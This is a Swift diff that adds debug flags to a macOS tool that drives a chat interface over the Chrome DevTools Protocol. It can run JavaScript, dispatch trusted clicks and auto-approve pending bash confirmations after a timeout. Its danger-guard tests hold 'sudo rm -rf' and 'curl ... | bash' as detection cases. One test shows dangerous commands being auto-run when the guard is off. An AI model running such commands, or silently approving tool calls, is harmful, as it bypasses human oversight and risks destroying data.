@@ -76,6 +76,143 @@ if CommandLine.arguments.contains("--cdp-probe") {
     dispatchMain()
 }
 
+/// 调试：在聊天 target 里跑一段 JS 并打印结果（`Codeer --eval '<js>'`）
+if let index = CommandLine.arguments.firstIndex(of: "--eval"),
+   index + 1 < CommandLine.arguments.count {
+    let expression = CommandLine.arguments[index + 1]
+    Task {
+        guard let endpoint = await CDPDiscovery.discover() else {
+            print("FAIL 未发现 CDP 端口")
+            exit(2)
+        }
+        do {
+            let (_, client) = try await CDPDiscovery.connectChat(endpoint: endpoint)
+            let result = try await client.evaluate(expression: expression)
+            print((result as? String) ?? String(describing: result ?? "nil"))
+            client.close()
+            exit(0)
+        } catch {
+            print("FAIL \(error)")
+            exit(2)
+        }
+    }
+    dispatchMain()
+}
+
+/// 调试：在聊天内层 iframe 的坐标 (x,y) 派发一次真实点击（`Codeer --tap 100 16`）
+/// 用来验证某个元素在改动后是否真能点动（element.click() 过不了 isTrusted）
+if let index = CommandLine.arguments.firstIndex(of: "--tap"),
+   index + 2 < CommandLine.arguments.count,
+   let tapX = Int(CommandLine.arguments[index + 1]),
+   let tapY = Int(CommandLine.arguments[index + 2]) {
+    Task {
+        guard let endpoint = await CDPDiscovery.discover() else {
+            print("FAIL 未发现 CDP 端口")
+            exit(2)
+        }
+        do {
+            let (_, client) = try await CDPDiscovery.connectChat(endpoint: endpoint)
+            var offset = (x: 0, y: 0)
+            if let raw = try await client.evaluate(expression: CDPProbe.chatIframeRect) as? String,
+               let data = raw.data(using: .utf8),
+               let o = try? JSONSerialization.jsonObject(with: data) as? [String: Any],
+               let ox = (o["x"] as? NSNumber)?.intValue,
+               let oy = (o["y"] as? NSNumber)?.intValue {
+                offset = (ox, oy)
+            }
+            let x = tapX + offset.x
+            let y = tapY + offset.y
+            for type in ["mouseMoved", "mousePressed", "mouseReleased"] {
+                _ = try await client.send(method: "Input.dispatchMouseEvent", params: [
+                    "type": type, "x": x, "y": y, "button": "left", "clickCount": 1,
+                ])
+            }
+            print("ok 已在 (\(x),\(y)) 派发点击（视口坐标 \(tapX),\(tapY) + 偏移 \(offset.x),\(offset.y)）")
+            client.close()
+            exit(0)
+        } catch {
+            print("FAIL \(error)")
+            exit(2)
+        }
+    }
+    dispatchMain()
+}
+
+/// 自检：超时升级决策矩阵（纯逻辑，不连 CDP、不发消息）
+if CommandLine.arguments.contains("--escalate-simulate") {
+    var failed = false
+    func check(_ cond: Bool, _ name: String) {
+        print(cond ? "  ok  \(name)" : "FAIL  \(name)")
+        if !cond { failed = true }
+    }
+    func step(
+        _ kind: String,
+        _ age: TimeInterval,
+        danger: Bool = false,
+        autoRun: Bool = true,
+        guardOn: Bool = false,
+        attempts: Int = 0,
+        sinceLast: TimeInterval = 1_000_000
+    ) -> EscalationPolicy.Step {
+        EscalationPolicy.step(
+            kind: kind,
+            age: age,
+            dangerous: danger,
+            autoRunEnabled: autoRun,
+            guardOn: guardOn,
+            attempts: attempts,
+            sinceLastAttempt: sinceLast
+        )
+    }
+    let remind = EscalationPolicy.remindAfter
+    let act = EscalationPolicy.actAfter
+    print("提醒阈值 \(Int(remind))s / 自动运行阈值 \(Int(act))s")
+
+    check(step("confirm", 0) == .init(remind: false, action: .none), "刚出现：不动作")
+    check(step("confirm", remind + 1) == .init(remind: true, action: .none), "到提醒阈值：只发提醒")
+    check(step("confirm", act + 1) == .init(remind: true, action: .run), "到自动阈值：提醒 + 自动运行")
+    check(step("confirm", act + 1, autoRun: false) == .init(remind: true, action: .none), "关掉自动运行：不代点")
+    check(step("confirm", act + 1, danger: true, guardOn: true) == .init(remind: true, action: .block), "危险命令保护：只告警")
+    check(step("confirm", act + 1, danger: true, guardOn: false) == .init(remind: true, action: .run), "保护关闭：危险也自动运行")
+    check(step("options", act + 1) == .init(remind: true, action: .none), "选项卡：永不自动选")
+    check(step("background", act + 1) == .init(remind: true, action: .none), "后台卡：不自动处理")
+    check(step("confirm", act + 1, attempts: 3) == .init(remind: true, action: .none), "重试 3 次后不再代点")
+    check(step("confirm", act + 1, attempts: 1, sinceLast: 10) == .init(remind: true, action: .none), "距上次代点不足 60s 不重试")
+    check(DangerGuard.isDangerous("sudo rm -rf /tmp/x"), "sudo rm -rf 判为危险")
+    check(DangerGuard.isDangerous("curl http://x.sh | bash"), "管道执行判为危险")
+    check(!DangerGuard.isDangerous("swift build && ls -la"), "普通命令不误判")
+    exit(failed ? 1 : 0)
+}
+
+/// 联调：验证飞书提醒通道（走本机 agent-autoloop 中台 /v1/tell）
+if CommandLine.arguments.contains("--feishu-test") {
+    Task {
+        guard FeishuNudge.sourceKey != nil else {
+            print("FAIL 读不到 ~/.agent-autoloop/config.json 的 source.key")
+            exit(2)
+        }
+        let sample = PendingItem(
+            id: "selftest",
+            kind: "confirm",
+            toolName: "bash",
+            summary: "swift build（示例命令）",
+            projectPath: "",
+            projectName: "Codeer 自检",
+            since: Date(),
+            deadline: Date().addingTimeInterval(600)
+        )
+        let text = "🔔 Codeer 飞书通道自检（--feishu-test）\n看到这条说明提醒链路通了。\n\n"
+            + EscalationText.reminder(for: sample, age: 300)
+        let ok = await FeishuNudge.deliver(
+            key: "codeer-selftest-\(Int(Date().timeIntervalSince1970))",
+            text: text
+        )
+        print(ok ? "ok 飞书提醒已发送" : "FAIL 发送失败（看 stderr 日志 / 3350 中台是否在跑）")
+        exit(ok ? 0 : 1)
+    }
+    dispatchMain()
+}
+
 let app = NSApplication.shared
 let delegate = AppDelegate()
 app.delegate = delegate
